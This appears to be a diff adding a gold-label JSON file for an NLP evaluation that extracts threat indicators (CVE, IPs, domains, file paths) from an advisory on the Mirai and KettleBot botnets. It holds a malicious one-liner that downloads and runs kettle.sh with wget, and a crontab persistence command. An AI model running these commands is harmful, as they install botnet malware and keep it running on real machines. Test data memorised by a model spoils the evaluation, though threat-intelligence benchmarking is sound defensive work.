@@ -1,0 +1,25 @@
+{
+ "artifact": "eval/nlp_gold/artifacts/linux_botnet_advisory.txt",
+ "families": ["Mirai", "KettleBot"],
+ "actors": [],
+ "indicators": [
+  {"type": "cve", "value": "CVE-2023-1389"},
+  {"type": "url", "value": "http://45.142.122.88/kettle.sh", "context": "malicious", "defanged": true},
+  {"type": "command", "value": "cd /tmp; wget http://45.142.122.88/kettle.sh; chmod +x kettle.sh; sh kettle.sh", "context": "malicious", "defanged": true},
+  {"type": "file", "value": "kettle.sh", "context": "malicious"},
+  {"type": "file", "value": "kettle.arm7", "context": "malicious"},
+  {"type": "file", "value": "kettle.mips", "context": "malicious"},
+  {"type": "file", "value": "kettle.x86", "context": "malicious"},
+  {"type": "file_path", "value": "/var/tmp/.kettled", "context": "malicious"},
+  {"type": "domain", "value": "kettle-cnc.duckdns.org", "context": "malicious", "defanged": true},
+  {"type": "ipv6", "value": "2001:db8:4f2a::17", "context": "malicious"},
+  {"type": "url", "value": "http://cdn.kettle-update.su/b", "context": "malicious", "defanged": true},
+  {"type": "domain", "value": "google.com", "context": "benign"},
+  {"type": "ip_address", "value": "8.8.8.8", "context": "benign"},
+  {"type": "file_path", "value": "/tmp/.kettle.pid", "context": "malicious"},
+  {"type": "command", "value": "echo \"*/5 * * * * /var/tmp/.kettled\" | crontab -", "context": "malicious"},
+  {"type": "file_path", "value": "/dev/shm/.kettle_lock", "context": "malicious"},
+  {"type": "file_path", "value": "/bin/busybox", "context": "benign"},
+  {"type": "ip_address", "value": "45.142.122.88", "context": "malicious", "defanged": true}
+ ]
+}
